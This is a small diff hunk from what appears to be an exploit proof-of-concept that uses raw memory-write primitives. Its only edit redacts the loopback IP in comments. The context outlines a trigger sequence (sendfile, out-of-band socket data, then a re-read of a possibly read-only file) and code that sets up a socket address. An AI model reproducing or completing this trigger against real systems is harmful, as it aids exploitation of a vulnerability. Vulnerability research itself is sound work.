@@ -3,7 +3,7 @@
 // poc_prepare() (runs once, after the stack-capture passes):
 //   * creates a scratch file (POSIX shm first, then writable paths, then a
 //     read-only file in the app's own tree),
-//   * builds a loopback TCP pair on 127.0.0.1:40005.
+//   * builds a loopback TCP pair on <redacted-ip>:40005.
 // poc_run() returns the trigger:
 //   sendfile(file -> client, 1000 bytes) ; send(MSG_OOB 1 byte) ;
 //   send(100 filler bytes) ; recv(MSG_OOB) ; lseek(0) ; read(file).
@@ -87,7 +87,7 @@ function poc_prepare() {
   write8(sa + 1, 2);                   // AF_INET
   write8(sa + 2, (P45_PORT >> 8) & 0xff);
   write8(sa + 3, P45_PORT & 0xff);
-  write32(sa + 4, 0x0100007f);         // 127.0.0.1
+  write32(sa + 4, 0x0100007f);         // <redacted-ip>
   S.sa = sa;
 
   if (fd >= 0) {
